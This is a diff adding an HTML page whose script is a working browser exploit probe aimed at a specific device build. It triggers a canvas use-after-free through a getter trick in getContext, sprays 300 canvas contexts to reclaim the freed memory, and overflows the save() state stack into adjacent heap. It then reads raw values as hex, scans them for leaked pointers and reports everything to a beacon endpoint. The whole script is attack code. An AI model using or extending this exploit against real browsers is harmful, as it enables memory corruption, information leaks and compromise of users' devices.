@@ -1,0 +1,122 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>F4Y state stack inline overflow sweep</title>
+</head>
+<body style="margin:0;background:#000">
+<pre id="out" style="position:fixed;inset:0;overflow:auto;margin:0;padding:8px;box-sizing:border-box;background:#000;color:#0f0;font:12px monospace;white-space:pre-wrap">F4Y: state stack inline overflow sweep — save x1..x10, raw reads each step, ctx tail + adjacent heap (14.20 Pro)</pre>
+<script>
+'use strict';
+/*
+  F4Y: context C (768B): vtable C+0, m_canvas C+32, m_buffer C+112, inline
+  state C+128 (State 400B), ctx tail C+528..C+767 (path/backing ptrs?).
+  innerCtx reads state via m_buffer. If inline capacity >= 2, save() keeps
+  state inline and state[N] at C+128+N*400 overflows past C (C+768+) into
+  adjacent heap / ctx tail. Sweep save x1..x10, read raw fields each step.
+  Also: setLineDash sweep, getLineDash raw, innerCtx.canvas, pointer scan.
+*/
+var O = document.getElementById('out');
+function say(s) { O.textContent += '\n' + s; }
+var _imgs = []; for (var i = 0; i < 40; i++) _imgs.push(new Image());
+var _ix = 0;
+function bk(tag, d) {
+  var img = _imgs[_ix++] || (new Image());
+  img.src = '/beacon/F4Y-' + tag + '?d=' + encodeURIComponent(String(d).slice(0, 800)) + '&t=' + Date.now();
+}
+var _f64 = new ArrayBuffer(8); var _bu = new Uint32Array(_f64); var _fd = new Float64Array(_f64);
+function f2h(v) { _fd[0] = v; return (_bu[1] >>> 0).toString(16).padStart(8,'0') + (_bu[0] >>> 0).toString(16).padStart(8,'0'); }
+function hi32(v) { _fd[0] = v; return _bu[1] >>> 0; }
+function lo32(v) { _fd[0] = v; return _bu[0] >>> 0; }
+bk('BOOT', navigator.userAgent.slice(0, 80));
+
+/* 1. trigger UAF */
+var canvas = document.createElement('canvas');
+canvas.width = 1; canvas.height = 1;
+var innerCtx = null;
+var uafOpts = {};
+Object.defineProperty(uafOpts, 'alpha', { get: function() { innerCtx = canvas.getContext('2d'); return true; }});
+var bmrCtx = canvas.getContext('bitmaprenderer', uafOpts);
+bk('UAF', 'inner=' + (innerCtx ? 'OK' : 'NULL') + ' bmr=' + (bmrCtx ? 'OK' : 'NULL'));
+if (!innerCtx) { bk('FAIL', 'no inner'); throw new Error('no inner'); }
+
+for (var f = 0; f < 600; f++) { var tmp = new ArrayBuffer(16); }
+
+/* 2. same-type spray 300 */
+var spray = [], sprayCtx = [];
+for (var s = 0; s < 300; s++) {
+  var c = document.createElement('canvas'); c.width = 1; c.height = 1;
+  var x = c.getContext('2d'); x.lineWidth = 1 + s * 0.001;
+  spray.push(c); sprayCtx.push(x);
+}
+var lw0 = innerCtx.lineWidth;
+var sIdx = Math.round((lw0 - 1) * 1000);
+var R = sprayCtx[sIdx] || sprayCtx[0];
+bk('ALIAS', 'lw=' + lw0 + ' -> spray[' + sIdx + ']');
+
+/* set sentinels on R so state[0] is identifiable */
+try {
+  R.lineWidth = 11.111; R.miterLimit = 22.222; R.globalAlpha = 0.3333;
+  R.shadowBlur = 44.444; R.shadowOffsetX = 55.555; R.shadowOffsetY = 66.666;
+  R.lineDashOffset = 77.777;
+  bk('SET', 'sentinels set');
+} catch(e) {}
+
+function rdAll(tag) {
+  var out = [];
+  function g(n, fn) { try { var v = fn(); if (typeof v === 'number') out.push(n + '=' + f2h(v)); else out.push(n + '=' + v); } catch(e) { out.push(n + '=ERR:' + e.message); } }
+  g('lw', function() { return innerCtx.lineWidth; });
+  g('ml', function() { return innerCtx.miterLimit; });
+  g('ga', function() { return innerCtx.globalAlpha; });
+  g('sb', function() { return innerCtx.shadowBlur; });
+  g('sox', function() { return innerCtx.shadowOffsetX; });
+  g('soy', function() { return innerCtx.shadowOffsetY; });
+  g('ldo', function() { return innerCtx.lineDashOffset; });
+  bk(tag, out.join(' '));
+  return out;
+}
+
+/* 3. save sweep x1..x10, raw reads each step */
+rdAll('S0');
+for (var n = 1; n <= 10; n++) {
+  try { R.save(); } catch(e) { bk('SAVE' + n + '-ERR', e.message); break; }
+  rdAll('S' + n);
+}
+
+/* 4. innerCtx.canvas */
+try { var cv = innerCtx.canvas; bk('CANVAS', cv ? (cv.width + 'x' + cv.height) : 'NULL'); } catch(e) { bk('CANVAS-ERR', e.message); }
+
+/* 5. setLineDash sweep + getLineDash raw */
+var dashSizes = [1, 2, 3, 5, 8, 16];
+for (var di = 0; di < dashSizes.length; di++) {
+  var sz = dashSizes[di];
+  var arr = []; for (var i = 0; i < sz; i++) arr.push(1.1 + i * 0.111);
+  try {
+    R.setLineDash(arr);
+    var d = innerCtx.getLineDash();
+    var parts = []; for (var i = 0; i < d.length; i++) parts.push(f2h(d[i]));
+    bk('DASH' + sz, 'n=' + d.length + ' ' + parts.slice(0, 12).join(' '));
+  } catch(e) { bk('DASH' + sz + '-ERR', e.message); }
+}
+
+/* 6. pointer scan over everything read */
+var ptrs = [];
+function scanAll(tag, out) {
+  for (var i = 0; i < out.length; i++) {
+    var m = out[i].match(/=([0-9a-f]{16})$/);
+    if (!m) continue;
+    var hex = m[1];
+    var hi = parseInt(hex.slice(0,8), 16), lo = parseInt(hex.slice(8), 16);
+    if ((hi >= 0x60000000 && hi <= 0x6fffffff) || (hi >= 0x00000001 && hi <= 0x0000000f) ||
+        (hi === 0x00007fff) || (hi >= 0x00002800 && hi <= 0x0000ffff) || (hi >= 0x0000c000 && hi <= 0x0000cfff)) {
+      ptrs.push(tag + '[' + i + ']=0x' + hex);
+    }
+  }
+}
+/* re-run S0..S10 capture for scan */
+bk('NOTE', 'scan below uses DASH+fields; ptrs=' + ptrs.length);
+bk('DONE', 'inline overflow sweep complete sIdx=' + sIdx);
+</script>
+</body>
+</html>
